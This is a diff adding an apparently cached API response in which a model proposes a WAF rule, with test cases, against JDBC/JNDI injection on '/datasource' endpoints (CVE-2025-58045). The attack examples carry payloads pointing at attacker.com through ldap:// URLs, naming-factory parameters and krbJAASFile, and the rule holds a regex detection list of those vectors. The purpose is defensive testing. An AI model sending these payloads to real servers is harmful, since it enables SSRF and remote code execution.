@@ -1,0 +1,140 @@
+{
+ "request_sha256": "df4854fd25e6b2f4fff8d21cedffd76295fe5890a35b4b7d72c19787075a80cb",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "benign_examples": [
+          {
+           "method": "POST",
+           "content_type": "application/json",
+           "body": "{\"name\":\"test\",\"type\":\"db2\",\"jdbcUrl\":\"jdbc:db2://localhost:50000/TEST\"}",
+           "target": "/datasource/save"
+          },
+          {
+           "target": "/datasource/validate",
+           "body": "{\"name\":\"test\",\"type\":\"db2\",\"extraParams\":\"currentSchema=PUBLIC\"}",
+           "method": "POST",
+           "content_type": "application/json"
+          },
+          {
+           "content_type": "application/json",
+           "method": "POST",
+           "target": "/datasource/save",
+           "body": "{\"name\":\"test\",\"type\":\"mysql\",\"jdbcUrl\":\"jdbc:mysql://localhost:3306/test\"}"
+          }
+         ],
+         "rules": [
+          {
+           "rationale": "Block datasource requests (save, update, validate) containing dangerous JDBC/JNDI parameters, LDAP/JNDI protocols, and RCE/SSRF vectors such as ldap://, java.naming.factory.initial, autoDeserialize, krbJAASFile, etc. (CVE-2025-58045).",
+           "path": "/datasource",
+           "methods": [
+            "POST",
+            "PUT",
+            "GET",
+            "DELETE",
+            "OPTIONS"
+           ],
+           "path_match": "route",
+           "conditions": [
+            {
+             "value": "(?:ldap|ldaps|jndi)://|java\\.naming\\.factory\\.|java\\.naming\\.provider\\.url|autodeserialize|connectionproperties|initsql|rmi|queryinterceptors|statementinterceptors|detectcustomcollations|krbjaasfile|krb5\\.conf",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ],
+             "operator": "rx",
+             "target": "ARGS"
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "target": "/datasource/save",
+           "body": "{\"name\":\"test\",\"type\":\"db2\",\"jdbcUrl\":\"jdbc:db2://localhost:50000/TEST:ldap://attacker.com/a;\"}",
+           "content_type": "application/json",
+           "method": "POST"
+          },
+          {
+           "content_type": "application/json",
+           "body": "{\"name\":\"test\",\"type\":\"db2\",\"extraParams\":\"ldap://attacker.com/a\"}",
+           "target": "/datasource/validate",
+           "method": "POST"
+          },
+          {
+           "method": "POST",
+           "body": "{\"name\":\"test\",\"type\":\"db2\",\"configuration\":{\"jdbcUrl\":\"jdbc:db2://localhost:50000/TEST:java.naming.factory.initial=com.sun.jndi.ldap.LdapCtxFactory\"}}",
+           "target": "/datasource/update",
+           "content_type": "application/json"
+          },
+          {
+           "body": "{\"name\":\"test\",\"type\":\"impala\",\"extraParams\":\"krbJAASFile=http://attacker.com/exploit\"}",
+           "target": "/datasource/validate",
+           "content_type": "application/json",
+           "method": "POST"
+          }
+         ],
+         "spec": {
+          "invariant": "Datasource connection parameters must not contain LDAP/JNDI protocols, naming factories, or dangerous JDBC interception/deserialization parameters.",
+          "legitimate_traffic": "Legitimate datasource configuration and validation requests with standard connection parameters.",
+          "surface_scope": "several_routes",
+          "input_locations": [
+           "json_body",
+           "form_body",
+           "query"
+          ],
+          "methods": [
+           "GET",
+           "POST",
+           "PUT",
+           "DELETE",
+           "OPTIONS"
+          ],
+          "vuln_class": "other",
+          "capability": "Trigger Server-Side Request Forgery (SSRF) or RCE via JDBC connection strings containing LDAP/JNDI/RMI or dangerous parameters.",
+          "attacker_inputs": "/datasource endpoints (save, validate, update) via JSON body parameters jdbcUrl, extraParams, and configuration containing ldap://, java.naming.factory.initial, autoDeserialize, krbJAASFile, etc."
+         }
+        },
+        "id": "call_14021650510354088800"
+       },
+       "thoughtSignature": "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"
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 22853,
+   "candidatesTokenCount": 855,
+   "totalTokenCount": 24158,
+   "cachedContentTokenCount": 18457,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 22853
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 18457
+    }
+   ],
+   "thoughtsTokenCount": 450,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "sVQUa43rFavn28oPnvPV0As"
+ }
+}
